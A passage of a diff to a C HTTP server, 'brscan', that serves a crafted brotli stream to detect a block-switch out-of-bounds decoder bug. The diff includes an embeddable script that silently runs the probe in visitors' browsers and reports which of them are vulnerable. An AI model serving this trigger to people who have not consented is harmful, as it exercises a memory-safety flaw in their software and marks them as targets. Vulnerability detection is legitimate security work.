@@ -1,14 +1,14 @@
 /*
  * brscan - detector for CVE-2026-111497 (brotli block switch past the ring
- * buffer). A vulnerable decoder answers our stream with 8 391 286 bytes where
+ * buffer). A vulnerable decoder answers the stream with 8 391 286 bytes where
  * a patched one stops at 5 098, so the verdict is just the body length.
  *
- * The probe body is identical for everyone, so it sits in the page cache once
- * and goes out through sendfile(): no user space copies, no per connection
- * buffers.
+ * The probe body is identical for everyone: one sealed memfd, sendfile() out of
+ * it, no per connection buffers. Waits between the body stages run through a
+ * per worker timerfd queue instead of polling.
  *
  *   brscan gen payload.bin
- *   brscan serve payload.bin [port] [workers] [stage1_len]
+ *   brscan serve [payload.bin|-] [port] [workers]
  *   brscan probe http://host:port/oob?force=1
  *
  * server routes: /oob /report /brscan.js /stats
@@ -24,76 +24,90 @@
 #include <pthread.h>
 #include <signal.h>
 #include <stdarg.h>
+#include <stdbool.h>
 #include <stdint.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
 #include <strings.h>
 #include <sys/epoll.h>
-#include <sys/sendfile.h>
+#include <sys/mman.h>
 #include <sys/resource.h>
+#include <sys/sendfile.h>
 #include <sys/socket.h>
 #include <sys/stat.h>
+#include <sys/time.h>
+#include <sys/timerfd.h>
 #include <time.h>
 #include <unistd.h>
 
-// stage1 must leave in 64 KiB pieces, stage2 in 16 byte pieces with a pause,
-// otherwise the decoder buffers them and the switch never happens
-#define WINDOW    65536
-#define TAILSTEP  16
-#define TAILMS    20
-#define HOLDMS    40
+#define MAXCONN          20000
+#define WINDOW           (1024 * 1024)  // per sendfile(); keep it a multiple of the socket buffer
+#define TAILSTEP         16
+#define HOLDMS           40
+#define IDLE_MS          15000
+#define KEEPSEEN         (6 * 3600)
+#define INBUF_SZ         2048
+#define OUTBUF_SZ        2048
+#define VULNLEN          8391286
+// a patched decoder never gets past 5172 bytes, so anything above that already
+// means the switch was accepted
+#define PATCHELEN        5200
+#define TAILMS           20
+#define ERR_BLOCK_SWITCH (-17)
 
-// per worker, multiplied by the worker count
-#define MAXCONN   20000
-#define KEEPSEEN  (6 * 3600)
-#define IDLE_MS   15000
-
-#define INBUF     2048
-#define OUTBUF    2048
-
-#define VULNLEN   8391286
-
-static const char *payload_path;
-static off_t stage1_len;
-static off_t payload_len;
-static int payload_fd;
-
-enum { ST_READING, ST_REPLY, ST_BODY1, ST_HOLD, ST_BODY2, ST_TAILWAIT };
+enum {
+    ST_FREE = 0,
+    ST_READING,
+    ST_REPLY,
+    ST_BODY1,
+    ST_HOLD,
+    ST_BODY2,
+    ST_FINAL_CHUNK
+};
 
 struct client {
     int fd;
-    int slot;           // index in clients[], makes removal O(1)
+    int slot;
     int state;
-    uint32_t evmask;    // current epoll interest, so watch() can skip no-ops
-    off_t sent;         // bytes of the current stage already out
-    size_t left;        // bytes of the current chunk still to send
-    int part;           // 0 - chunk header, 1 - sendfile, 2 - CRLF
-    char in[INBUF];
+    uint32_t evmask;
+    off_t sent;
+    size_t left;
+    int part;
+    int in_hold;
+    int close_after;
+    long until;
+    long last_active;
+    struct client *hold_prev;
+    struct client *hold_next;
+    struct client *free_next;
+    char in[INBUF_SZ];
     size_t in_len;
-    char out[OUTBUF];
+    char out[OUTBUF_SZ];
     size_t out_pos;
     size_t out_len;
-    long until;         // deadline of the pause
-    long last_active;   // last network activity, for the idle timer
-    int close_after;    // close the socket once the reply is out
     char ip[46];
 };
 
-static __thread int epfd;
-static __thread struct client *clients[MAXCONN];
-static __thread int nclients;
-static unsigned long nprobes, nvuln, nother, live_conns;
-// global totals, /stats has to report the process and not a single worker
-static unsigned long tot_probes, tot_vuln, tot_other;
+static int payload_fd = -1;
+static off_t stage1_len;
+static off_t stage2_len;
+static off_t payload_len;
+static uint8_t stage2_buf[256];
 
-struct seen {
-    uint64_t key;
-    long when;
-};
-static struct seen *seentab;
-static size_t seenmask;
-static pthread_mutex_t seenlock = PTHREAD_MUTEX_INITIALIZER;
+static volatile sig_atomic_t g_stop = 0;
+static unsigned long nprobes, nvuln, nother, total_conns;
+
+static __thread int epfd = -1;
+static __thread int hold_tfd = -1;
+static __thread struct client *pool;
+static __thread struct client *free_head;
+static __thread struct client *active_clients[MAXCONN];
+static __thread int nclients;
+static __thread struct client *hold_head;
+static __thread struct client *hold_tail;
+
+static int tag_listen, tag_timer;
 
 static long nowms(void) {
     struct timespec ts;
@@ -108,8 +122,9 @@ static void logf_(const char *fmt, ...) {
     int n = vsnprintf(buf, sizeof buf, fmt, ap);
     va_end(ap);
     if (n <= 0) return;
-    if ((size_t)n >= sizeof buf) n = (int)sizeof buf - 1;
-    (void)!write(2, buf, (size_t)n);
+    if ((size_t)n >= sizeof buf) n = (int)(sizeof buf - 1);
+    ssize_t unused = write(2, buf, (size_t)n);
+    (void)unused;
 }
 
 static uint64_t hashstr(const char *s) {
@@ -121,26 +136,35 @@ static uint64_t hashstr(const char *s) {
     return h;
 }
 
-// ip and ua mixed together, zero is reserved for an empty slot
-static uint64_t seen_key(const char *ip, const char *ua) {
-    uint64_t a = hashstr(ip);
-    uint64_t b = hashstr(ua);
-    uint64_t k = a ^ (b * 0x9e3779b97f4a7c15ULL + (a << 6) + (a >> 2));
+/* ------------------------------- dedupe --------------------------------- */
+
+struct seen {
+    uint64_t key;
+    long when;
+};
+
+static struct seen *seentab;
+static size_t seenmask;
+static pthread_mutex_t seenlock = PTHREAD_MUTEX_INITIALIZER;
+
+static uint64_t make_seen_key(const char *ip, const char *ua) {
+    uint64_t h1 = hashstr(ip);
+    uint64_t h2 = hashstr(ua);
+    uint64_t k = h1 ^ (h2 * 0x9e3779b97f4a7c15ULL + (h1 << 6) + (h1 >> 2));
     return k ? k : 1;
 }
 
-// 1 - this ip+ua was probed recently, 0 - it was not and is now recorded.
-// Both under one lock, so two simultaneous requests cannot both fire.
 static int seen_check_and_mark(uint64_t key) {
     long now = nowms() / 1000;
-    size_t stale = (size_t)-1;
+    size_t free_idx = (size_t)-1;
 
     pthread_mutex_lock(&seenlock);
     for (size_t k = 0; k < 16; k++) {
-        size_t i = (key + k) & seenmask;
-        struct seen *s = &seentab[i];
-        if (!s->key) {
-            if (stale == (size_t)-1) stale = i;
+        size_t idx = (key + k) & seenmask;
+        struct seen *s = &seentab[idx];
+
+        if (s->key == 0) {
+            if (free_idx == (size_t)-1) free_idx = idx;
             break;
         }
         if (s->key == key) {
@@ -152,27 +176,118 @@ static int seen_check_and_mark(uint64_t key) {
             pthread_mutex_unlock(&seenlock);
             return 0;
         }
-        if (stale == (size_t)-1 && now - s->when >= KEEPSEEN) stale = i;
+        if (free_idx == (size_t)-1 && (now - s->when) >= KEEPSEEN) {
+            free_idx = idx;
+        }
     }
-    size_t dst = stale != (size_t)-1 ? stale : (key & seenmask);
+
+    size_t dst = (free_idx != (size_t)-1) ? free_idx : (key & seenmask);
     seentab[dst].key = key;
     seentab[dst].when = now;
     pthread_mutex_unlock(&seenlock);
     return 0;
 }
 
+/* ---------------------- client pool, epoll and hold timer ---------------- */
+
+static int init_worker_pool(void) {
+    pool = calloc(MAXCONN, sizeof *pool);
+    if (!pool) return -1;
+    free_head = NULL;
+    for (int i = MAXCONN - 1; i >= 0; i--) {
+        pool[i].state = ST_FREE;
+        pool[i].free_next = free_head;
+        free_head = &pool[i];
+    }
+    return 0;
+}
+
+static struct client *alloc_client(void) {
+    if (!free_head) return NULL;
+    struct client *c = free_head;
+    free_head = c->free_next;
+    memset(c, 0, sizeof *c);
+    return c;
+}
+
+static void free_client(struct client *c) {
+    c->state = ST_FREE;
+    c->free_next = free_head;
+    free_head = c;
+}
+
 static void watch(struct client *c, uint32_t events) {
     if (c->evmask == events) return;
     struct epoll_event e = { .events = events, .data.ptr = c };
-    if (!epoll_ctl(epfd, EPOLL_CTL_MOD, c->fd, &e)) c->evmask = events;
+    if (epoll_ctl(epfd, EPOLL_CTL_MOD, c->fd, &e) == 0)
+        c->evmask = events;
 }
 
-static void drop(struct client *c);
+static void rearm_hold_timer(void) {
+    struct itimerspec its = {0};
+    if (hold_head) {
+        its.it_value.tv_sec  = hold_head->until / 1000;
+        its.it_value.tv_nsec = (hold_head->until % 1000) * 1000000L;
+    }
+    timerfd_settime(hold_tfd, TFD_TIMER_ABSTIME, &its, NULL);
+}
 
-// 0 - buffer empty, 1 - socket full, -1 - gone
+static void hold_enqueue(struct client *c, long deadline_ms) {
+    c->state = ST_HOLD;
+    c->until = deadline_ms;
+    c->in_hold = 1;
+    c->hold_prev = hold_tail;
+    c->hold_next = NULL;
+    if (hold_tail) hold_tail->hold_next = c;
+    else hold_head = c;
+    hold_tail = c;
+    if (hold_head == c) rearm_hold_timer();
+}
+
+static void hold_unlink(struct client *c) {
+    if (!c->in_hold) return;
+    int was_head = (hold_head == c);
+    if (c->hold_prev) c->hold_prev->hold_next = c->hold_next;
+    else hold_head = c->hold_next;
+    if (c->hold_next) c->hold_next->hold_prev = c->hold_prev;
+    else hold_tail = c->hold_prev;
+    c->hold_prev = c->hold_next = NULL;
+    c->in_hold = 0;
+    if (was_head) rearm_hold_timer();
+}
+
+static void drop(struct client *c) {
+    if (c->in_hold) hold_unlink(c);
+    epoll_ctl(epfd, EPOLL_CTL_DEL, c->fd, NULL);
+
+    int idx = c->slot;
+    struct client *last = active_clients[--nclients];
+    if (idx < nclients) {
+        active_clients[idx] = last;
+        last->slot = idx;
+    }
+    __atomic_fetch_sub(&total_conns, 1, __ATOMIC_RELAXED);
+    close(c->fd);
+    free_client(c);
+}
+
+/* ------------------------------ send machine ----------------------------- */
+
+static void set_cork(int fd, int on) {
+    int nodelay = !on;
+    if (on) {
+        setsockopt(fd, IPPROTO_TCP, TCP_NODELAY, &nodelay, sizeof nodelay);
+        setsockopt(fd, IPPROTO_TCP, TCP_CORK, &on, sizeof on);
+    } else {
+        setsockopt(fd, IPPROTO_TCP, TCP_CORK, &on, sizeof on);
+        setsockopt(fd, IPPROTO_TCP, TCP_NODELAY, &nodelay, sizeof nodelay);
+    }
+}
+
 static int push_out(struct client *c) {
     while (c->out_pos < c->out_len) {
-        ssize_t r = send(c->fd, c->out + c->out_pos, c->out_len - c->out_pos, MSG_NOSIGNAL);
+        ssize_t r = send(c->fd, c->out + c->out_pos,
+                         c->out_len - c->out_pos, MSG_NOSIGNAL);
         if (r > 0) {
             c->out_pos += (size_t)r;
             c->last_active = nowms();
@@ -195,12 +310,13 @@ static void queue_reply(struct client *c, const char *code, const char *type,
     int hl = snprintf(c->out, sizeof c->out,
         "HTTP/1.1 %s\r\nContent-Type: %s\r\nContent-Length: %zu\r\n"
         "Cache-Control: no-store\r\nAccess-Control-Allow-Origin: *\r\n"
-        "Connection: %s\r\n\r\n", code, type, n, close_after ? "close" : "keep-alive");
+        "Connection: %s\r\n\r\n",
+        code, type, n, close_after ? "close" : "keep-alive");
     if (hl < 0 || (size_t)hl + n > sizeof c->out) {
         drop(c);
         return;
     }
-    if (n) memcpy(c->out + hl, body, n);
+    if (n > 0) memcpy(c->out + hl, body, n);
 
     c->out_pos = 0;
     c->out_len = (size_t)hl + n;
@@ -209,10 +325,12 @@ static void queue_reply(struct client *c, const char *code, const char *type,
     c->state = ST_REPLY;
 
     int r = push_out(c);
-    if (r < 0) drop(c);
-    else if (!r) {
-        if (close_after) drop(c);
-        else {
+    if (r < 0) {
+        drop(c);
+    } else if (r == 0) {
+        if (c->close_after) {
+            drop(c);
+        } else {
             c->state = ST_READING;
             watch(c, EPOLLIN);
         }
@@ -224,6 +342,9 @@ static void begin_probe(struct client *c) {
         "HTTP/1.1 200 OK\r\nContent-Type: text/plain\r\nContent-Encoding: br\r\n"
         "Transfer-Encoding: chunked\r\nCache-Control: no-store\r\n"
         "Access-Control-Allow-Origin: *\r\nConnection: keep-alive\r\n\r\n";
+
+    set_cork(c->fd, 1);
+
     memcpy(c->out, head, sizeof head - 1);
     c->out_pos = 0;
     c->out_len = sizeof head - 1;
@@ -236,25 +357,18 @@ static void begin_probe(struct client *c) {
     watch(c, EPOLLOUT);
 }
 
-/*
- * Sends one range of the payload as chunked body. Pending header bytes always
- * go out before any sendfile data, otherwise a partial write would glue the
- * next chunk onto the previous one.
- *
- * 0 - range exhausted, 1 - call again on EPOLLOUT, -1 - error
- */
-static int step_range(struct client *c, off_t base, off_t limit,
-                      size_t chunk_max, int one_chunk) {
+static int step_body1(struct client *c) {
     for (;;) {
-        if (c->out_len) {
+        if (c->out_len > 0) {
             int r = push_out(c);
-            if (r) return r;
+            if (r != 0) return r;
         }
 
         if (c->part == 0) {
-            off_t rem = limit - c->sent;
+            off_t rem = stage1_len - c->sent;
             if (rem <= 0) return 0;
-            c->left = (size_t)rem < chunk_max ? (size_t)rem : chunk_max;
+
+            c->left = (size_t)rem < WINDOW ? (size_t)rem : WINDOW;
             int n = snprintf(c->out, sizeof c->out, "%zx\r\n", c->left);
             c->out_pos = 0;
             c->out_len = (size_t)n;
@@ -263,19 +377,16 @@ static int step_range(struct client *c, off_t base, off_t limit,
         }
 
         if (c->part == 1) {
-            off_t from = base + c->sent;
-            while (c->left) {
+            off_t from = c->sent;
+            while (c->left > 0) {
                 ssize_t r = sendfile(c->fd, payload_fd, &from, c->left);
                 if (r > 0) {
-                    c->sent = from - base;
+                    c->sent = from;
                     c->left -= (size_t)r;
                     c->last_active = nowms();
                     continue;
                 }
-                if (!r) {                       // truncated payload file
-                    errno = EIO;
-                    return -1;
-                }
+                if (r == 0) return -1;
                 if (errno == EINTR) continue;
                 if (errno == EAGAIN || errno == EWOULDBLOCK) {
                     watch(c, EPOLLOUT);
@@ -291,28 +402,77 @@ static int step_range(struct client *c, off_t base, off_t limit,
             continue;
         }
 
-        c->part = 0;
-        if (c->sent >= limit) return 0;
-        if (one_chunk) return 1;
+        if (c->part == 2) {
+            c->part = 0;
+            if (c->sent >= stage1_len) return 0;
+            return 1;
+        }
     }
 }
 
-static int step_body1(struct client *c) {
-    return step_range(c, 0, stage1_len, WINDOW, 1);
-}
-
 static int step_body2(struct client *c) {
-    return step_range(c, stage1_len, payload_len - stage1_len, TAILSTEP, 1);
+    if (c->out_len > 0) {
+        int r = push_out(c);
+        if (r != 0) return r;
+        if (c->sent >= stage2_len) return 0;
+    }
+
+    if (c->sent >= stage2_len) return 0;
+
+    off_t rem = stage2_len - c->sent;
+    size_t chunk = (size_t)rem < TAILSTEP ? (size_t)rem : TAILSTEP;
+
+    int hl = snprintf(c->out, sizeof c->out, "%zx\r\n", chunk);
+    if (hl < 0 || (size_t)hl + chunk + 2 > sizeof c->out) return -1;
+
+    memcpy(c->out + hl, stage2_buf + c->sent, chunk);
+    c->out[hl + chunk]     = '\r';
+    c->out[hl + chunk + 1] = '\n';
+    c->out_pos = 0;
+    c->out_len = (size_t)hl + chunk + 2;
+    c->sent += (off_t)chunk;
+
+    int r = push_out(c);
+    if (r != 0) return r;
+    if (c->sent >= stage2_len) return 0;
+
+    watch(c, EPOLLOUT);
+    return 1;
 }
 
-// header names must match as a whole word, and only at the start of a line
+static void flush_hold_queue(long now) {
+    uint64_t exp;
+    while (read(hold_tfd, &exp, sizeof exp) > 0) {}
+
+    int changed = 0;
+    while (hold_head && hold_head->until <= now) {
+        struct client *c = hold_head;
+        hold_head = c->hold_next;
+        if (hold_head) hold_head->hold_prev = NULL;
+        else hold_tail = NULL;
+        c->hold_prev = c->hold_next = NULL;
+        c->in_hold = 0;
+
+        c->state = ST_BODY2;
+        c->sent = 0;
+        c->left = 0;
+        c->part = 0;
+        c->last_active = now;
+        watch(c, EPOLLOUT);
+        changed = 1;
+    }
+    if (changed) rearm_hold_timer();
+}
+
+/* -------------------------------- routes --------------------------------- */
+
 static void header_value(const char *req, size_t len, const char *name,
                          char *out, size_t outsz) {
     size_t nl = strlen(name);
-    out[0] = 0;
+    out[0] = '\0';
     for (size_t i = 0; i + nl + 1 < len; i++) {
-        if (i && req[i - 1] != '\n') continue;
-        if (strncasecmp(req + i, name, nl) || req[i + nl] != ':') continue;
+        if (i > 0 && req[i - 1] != '\n') continue;
+        if (strncasecmp(req + i, name, nl) != 0 || req[i + nl] != ':') continue;
         const char *v = req + i + nl + 1;
         const char *end = req + len;
         while (v < end && (*v == ' ' || *v == '\t')) v++;
@@ -321,13 +481,11 @@ static void header_value(const char *req, size_t len, const char *name,
             out[j] = v[j];
             j++;
         }
-        out[j] = 0;
+        out[j] = '\0';
         return;
     }
 }
 
-// safari freezes its UA string on "iPhone OS 18_7", so this only screens
-// non-safari clients; anything it cannot parse is let through
 static int worth_probing(const char *ua) {
     const char *p = strstr(ua, "OS ");
     int maj = 0, min = 0, pat = 0;
@@ -344,33 +502,38 @@ static void route(struct client *c, const char *req, size_t len) {
         return;
     }
     size_t line_len = (size_t)(eol - req);
-    if (line_len < 4 || memcmp(req, "GET ", 4)) {
+    const char *sp1 = memchr(req, ' ', line_len);
+    if (!sp1) {
+        queue_reply(c, "400 Bad Request", "text/plain", "", 0, 1);
+        return;
+    }
+    if ((size_t)(sp1 - req) != 3 || memcmp(req, "GET", 3) != 0) {
         queue_reply(c, "405 Method Not Allowed", "text/plain", "", 0, 1);
         return;
     }
 
-    const char *target = req + 4;
-    size_t target_len = line_len - 4;
-    const char *sp = memchr(target, ' ', target_len);
-    if (sp) target_len = (size_t)(sp - target);
+    const char *target = sp1 + 1;
+    size_t rem = line_len - (size_t)(target - req);
+    const char *sp2 = memchr(target, ' ', rem);
+    size_t target_len = sp2 ? (size_t)(sp2 - target) : rem;
 
     const char *qmark = memchr(target, '?', target_len);
     size_t path_len = qmark ? (size_t)(qmark - target) : target_len;
-    const char *query = qmark ? qmark + 1 : NULL;
-    size_t query_len = qmark ? target_len - path_len - 1 : 0;
+    const char *query = qmark ? qmark + 1 : "";
+    size_t query_len = qmark ? (target_len - path_len - 1) : 0;
 
     char ua[256];
     header_value(req, len, "User-Agent", ua, sizeof ua);
 
-    if (path_len == 4 && !memcmp(target, "/oob", 4)) {
-        int force = query_len >= 6 && memmem(query, query_len, "force=", 6);
+    if (path_len == 4 && memcmp(target, "/oob", 4) == 0) {
+        int force = query_len >= 6 && memmem(query, query_len, "force=", 6) != NULL;
         if (!force) {
             if (!worth_probing(ua)) {
                 queue_reply(c, "204 No Content", "text/plain", "", 0, 0);
                 logf_("%s UA-SKIP\n", c->ip);
                 return;
             }
-            if (seen_check_and_mark(seen_key(c->ip, ua))) {
+            if (seen_check_and_mark(make_seen_key(c->ip, ua))) {
                 queue_reply(c, "204 No Content", "text/plain", "", 0, 0);
                 logf_("%s SEEN\n", c->ip);
                 return;
@@ -380,7 +543,7 @@ static void route(struct client *c, const char *req, size_t len) {
         return;
     }
 
-    if (path_len == 7 && !memcmp(target, "/report", 7)) {
+    if (path_len == 7 && memcmp(target, "/report", 7) == 0) {
         const char *p = query_len >= 4 ? memmem(query, query_len, "len=", 4) : NULL;
         long n = p ? strtol(p + 4, NULL, 10) : 0;
         if (n > VULNLEN / 2) __atomic_fetch_add(&nvuln, 1, __ATOMIC_RELAXED);
@@ -390,19 +553,19 @@ static void route(struct client *c, const char *req, size_t len) {
         return;
     }
 
-    if (path_len == 6 && !memcmp(target, "/stats", 6)) {
+    if (path_len == 6 && memcmp(target, "/stats", 6) == 0) {
         char b[192];
         int n = snprintf(b, sizeof b,
-            "{\"probes\":%lu,\"vuln\":%lu,\"other\":%lu,\"conns\":%lu}\n",
-            __atomic_load_n(&tot_probes, __ATOMIC_RELAXED),
-            __atomic_load_n(&tot_vuln, __ATOMIC_RELAXED),
-            __atomic_load_n(&tot_other, __ATOMIC_RELAXED),
-            __atomic_load_n(&live_conns, __ATOMIC_RELAXED));
+            "{\"probes\":%lu,\"match\":%lu,\"other\":%lu,\"conns\":%lu}\n",
+            __atomic_load_n(&nprobes, __ATOMIC_RELAXED),
+            __atomic_load_n(&nvuln, __ATOMIC_RELAXED),
+            __atomic_load_n(&nother, __ATOMIC_RELAXED),
+            __atomic_load_n(&total_conns, __ATOMIC_RELAXED));
         queue_reply(c, "200 OK", "application/json", b, (size_t)n, 0);
         return;
     }
 
-    if (path_len == 10 && !memcmp(target, "/brscan.js", 10)) {
+    if (path_len == 10 && memcmp(target, "/brscan.js", 10) == 0) {
         static const char js[] =
             "(function(){\n"
             "  var t0;\n"
@@ -410,8 +573,18 @@ static void route(struct client *c, const char *req, size_t len) {
             "  function run() {\n"
             "    t0 = Date.now();\n"
             "    fetch('/oob?force=1', {cache:'no-store'})\n"
-            "      .then(function(r) { return r.arrayBuffer(); })\n"
-            "      .then(function(b) { send('len=' + b.byteLength + '&t=' + (Date.now() - t0)); })\n"
+            "      .then(function(r) {\n"
+            "        var rd = r.body.getReader(), total = 0;\n"
+            "        function pump() {\n"
+            "          return rd.read().then(function(res) {\n"
+            "            if (res.done) return total;\n"
+            "            total += res.value.byteLength;\n"
+            "            return pump();\n"
+            "          });\n"
+            "        }\n"
+            "        return pump();\n"
+            "      })\n"
+            "      .then(function(len) { send('len=' + len + '&t=' + (Date.now() - t0)); })\n"
             "      .catch(function() { send('err=1&t=' + (Date.now() - t0)); });\n"
             "  }\n"
             "  function later() { setTimeout(run, 1500); }\n"
@@ -432,14 +605,25 @@ static void route(struct client *c, const char *req, size_t len) {
             "function say(s) { o.textContent += '\\n' + s; }\n"
             "var t0 = Date.now();\n"
             "fetch('/oob?force=1', {cache:'no-store'})\n"
-            "  .then(function(r) { return r.arrayBuffer(); })\n"
-            "  .then(function(b) {\n"
-            "    var bad = b.byteLength > V / 2;\n"
-            "    say('len=' + b.byteLength + ' ' + (Date.now() - t0) + 'ms -> ' +\n"
-            "        (bad ? 'vulnerable' : 'patched'));\n"
-            "    fetch('/report?len=' + b.byteLength, {cache:'no-store'});\n"
+            "  .then(function(r) {\n"
+            "    var rd = r.body.getReader(), total = 0;\n"
+            "    function pump() {\n"
+            "      return rd.read().then(function(res) {\n"
+            "        if (res.done) return total;\n"
+            "        total += res.value.byteLength;\n"
+            "        if (total > 10000) { rd.cancel(); return total; }\n"
+            "        return pump();\n"
+            "      });\n"
+            "    }\n"
+            "    return pump();\n"
             "  })\n"
-            "  .catch(function(e) { say('failed: ' + e); });\n"
+            "  .then(function(len) {\n"
+            "    var bad = len > V / 2;\n"
+            "    say('len=' + len + ' ' + (Date.now() - t0) + 'ms -> ' +\n"
+            "        (bad ? 'vulnerable' : 'patched'));\n"
+            "    fetch('/report?len=' + len, {cache:'no-store'});\n"
+            "  })\n"
+            "  .catch(function(e) { say('err: ' + e); });\n"
             "</script>\n";
         queue_reply(c, "200 OK", "text/html; charset=utf-8", page, sizeof page - 1, 0);
         return;
@@ -448,24 +632,40 @@ static void route(struct client *c, const char *req, size_t len) {
     queue_reply(c, "404 Not Found", "text/plain", "brscan\n", 7, 0);
 }
 
-struct worker_arg { int port; int id; };
+/* ------------------------------ worker loop ------------------------------ */
+
+struct worker_arg {
+    int port;
+    int id;
+};
 
 static void *serve_loop(void *arg) {
     struct worker_arg *wa = arg;
     int port = wa->port;
-    logf_("worker %d on :%d\n", wa->id, port);
+    int id = wa->id;
     free(wa);
 
-    epfd = epoll_create1(EPOLL_CLOEXEC);
-    if (epfd < 0) {
-        perror("epoll_create1");
+    if (init_worker_pool() < 0) {
+        perror("init_worker_pool");
         exit(1);
     }
+
+    epfd = epoll_create1(EPOLL_CLOEXEC);
+    hold_tfd = timerfd_create(CLOCK_MONOTONIC, TFD_NONBLOCK | TFD_CLOEXEC);
+    if (epfd < 0 || hold_tfd < 0) {
+        perror("epoll/timerfd");
+        exit(1);
+    }
+
+    // spare descriptor, so a run out of descriptors can still be accepted and dropped
+    int idle_fd = open("/dev/null", O_RDONLY | O_CLOEXEC);
 
     int ls = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
     int one = 1;
     setsockopt(ls, SOL_SOCKET, SO_REUSEPORT, &one, sizeof one);
     setsockopt(ls, SOL_SOCKET, SO_REUSEADDR, &one, sizeof one);
+    setsockopt(ls, IPPROTO_TCP, TCP_DEFER_ACCEPT, &one, sizeof one);
+
     struct sockaddr_in sa = {
         .sin_family = AF_INET,
         .sin_port = htons((uint16_t)port),
@@ -476,26 +676,42 @@ static void *serve_loop(void *arg) {
         exit(1);
     }
     listen(ls, 4096);
-    struct epoll_event e = { .events = EPOLLIN, .data.ptr = NULL };
-    epoll_ctl(epfd, EPOLL_CTL_ADD, ls, &e);
+
+    struct epoll_event ev_ls  = { .events = EPOLLIN, .data.ptr = &tag_listen };
+    struct epoll_event ev_tfd = { .events = EPOLLIN, .data.ptr = &tag_timer  };
+    epoll_ctl(epfd, EPOLL_CTL_ADD, ls, &ev_ls);
+    epoll_ctl(epfd, EPOLL_CTL_ADD, hold_tfd, &ev_tfd);
+
+    logf_("worker %d on :%d\n", id, port);
 
     struct epoll_event evs[512];
+    long last_sweep = nowms();
 
-    for (;;) {
-        int n = epoll_wait(epfd, evs, 512, 2);
+    while (!g_stop) {
+        int n = epoll_wait(epfd, evs, 512, 500);
+        if (n < 0) {
+            if (errno == EINTR) continue;
+            perror("epoll_wait");
+            break;
+        }
         long t = nowms();
 
         for (int i = 0; i < n; i++) {
-            struct client *c = evs[i].data.ptr;
-            if (!c) {
+            void *ptr = evs[i].data.ptr;
+
+            if (ptr == &tag_listen) {
                 for (;;) {
                     int fd = accept4(ls, NULL, NULL, SOCK_NONBLOCK | SOCK_CLOEXEC);
-                    if (fd < 0) break;
-                    if (nclients >= MAXCONN) {
-                        close(fd);
-                        continue;
+                    if (fd < 0) {
+                        if (errno == EMFILE && idle_fd >= 0) {
+                            close(idle_fd);
+                            idle_fd = accept4(ls, NULL, NULL, SOCK_CLOEXEC);
+                            if (idle_fd >= 0) close(idle_fd);
+                            idle_fd = open("/dev/null", O_RDONLY | O_CLOEXEC);
+                        }
+                        break;
                     }
-                    struct client *nc = calloc(1, sizeof *nc);
+                    struct client *nc = alloc_client();
                     if (!nc) {
                         close(fd);
                         continue;
@@ -506,35 +722,38 @@ static void *serve_loop(void *arg) {
                     nc->state = ST_READING;
                     nc->evmask = EPOLLIN;
                     nc->last_active = t;
+
                     struct sockaddr_in peer;
                     socklen_t pl = sizeof peer;
                     if (!getpeername(fd, (struct sockaddr *)&peer, &pl))
                         inet_ntop(AF_INET, &peer.sin_addr, nc->ip, sizeof nc->ip);
+
                     nc->slot = nclients;
-                    clients[nclients++] = nc;
-                    __atomic_fetch_add(&live_conns, 1, __ATOMIC_RELAXED);
-                    __atomic_fetch_add(&tot_probes,
-                        __atomic_load_n(&nprobes, __ATOMIC_RELAXED), __ATOMIC_RELAXED);
-                    __atomic_fetch_add(&tot_vuln,
-                        __atomic_load_n(&nvuln, __ATOMIC_RELAXED), __ATOMIC_RELAXED);
-                    __atomic_fetch_add(&tot_other,
-                        __atomic_load_n(&nother, __ATOMIC_RELAXED), __ATOMIC_RELAXED);
+                    active_clients[nclients++] = nc;
+                    __atomic_fetch_add(&total_conns, 1, __ATOMIC_RELAXED);
+
                     struct epoll_event ne = { .events = EPOLLIN, .data.ptr = nc };
                     epoll_ctl(epfd, EPOLL_CTL_ADD, fd, &ne);
                 }
                 continue;
             }
+
+            if (ptr == &tag_timer) {
+                flush_hold_queue(t);
+                continue;
+            }
+
+            struct client *c = ptr;
+
             if (evs[i].events & (EPOLLERR | EPOLLHUP)) {
                 drop(c);
                 continue;
             }
 
-            unsigned ev = evs[i].events;
-
-            if (c->state == ST_READING && (ev & EPOLLIN)) {
+            if (c->state == ST_READING && (evs[i].events & EPOLLIN)) {
                 for (;;) {
                     size_t space = sizeof c->in - 1 - c->in_len;
-                    if (!space) {
+                    if (space == 0) {
                         queue_reply(c, "431 Request Header Fields Too Large",
                                     "text/plain", "", 0, 1);
                         break;
@@ -542,7 +761,7 @@ static void *serve_loop(void *arg) {
                     ssize_t r = recv(c->fd, c->in + c->in_len, space, 0);
                     if (r > 0) {
                         c->in_len += (size_t)r;
-                        c->in[c->in_len] = 0;
+                        c->in[c->in_len] = '\0';
                         c->last_active = t;
                         if (memmem(c->in, c->in_len, "\r\n\r\n", 4)) {
                             route(c, c->in, c->in_len);
@@ -550,7 +769,10 @@ static void *serve_loop(void *arg) {
                         }
                         continue;
                     }
-                    if (!r) { drop(c); break; }
+                    if (r == 0) {
+                        drop(c);
+                        break;
+                    }
                     if (errno == EINTR) continue;
                     if (errno == EAGAIN || errno == EWOULDBLOCK) break;
                     drop(c);
@@ -559,160 +781,136 @@ static void *serve_loop(void *arg) {
                 continue;
             }
 
-            if (c->state == ST_REPLY && (ev & EPOLLOUT)) {
+            if (!(evs[i].events & EPOLLOUT)) continue;
+
+            if (c->state == ST_REPLY) {
                 int r = push_out(c);
-                if (r < 0) drop(c);
-                else if (!r) {
-                    if (c->close_after) drop(c);
-                    else {
+                if (r == 0) {
+                    if (c->close_after) {
+                        drop(c);
+                    } else {
                         c->state = ST_READING;
                         watch(c, EPOLLIN);
                     }
+                } else if (r < 0) {
+                    drop(c);
                 }
-                continue;
-            }
-            if (c->state == ST_HOLD) {
-                if (t >= c->until) {
-                    c->state = ST_BODY2;
-                    c->sent = 0;
-                    c->left = 0;
-                    c->part = 0;
-                    c->last_active = t;
-                    watch(c, EPOLLOUT);
-                }
-                continue;
-            }
-            if (c->state == ST_TAILWAIT) {
-                if (t >= c->until) {
-                    c->state = ST_BODY2;
-                    watch(c, EPOLLOUT);
-                }
-                continue;
-            }
-            if (!(ev & EPOLLOUT)) continue;
-
-            if (c->state == ST_BODY1) {
+            } else if (c->state == ST_BODY1) {
                 int r = step_body1(c);
-                if (!r) {
-                    c->state = ST_HOLD;
-                    c->until = t + HOLDMS;
-                    watch(c, 0);        // no EPOLLIN: an early FIN would spin
+                if (r == 0) {
+                    set_cork(c->fd, 0);
+                    watch(c, 0);
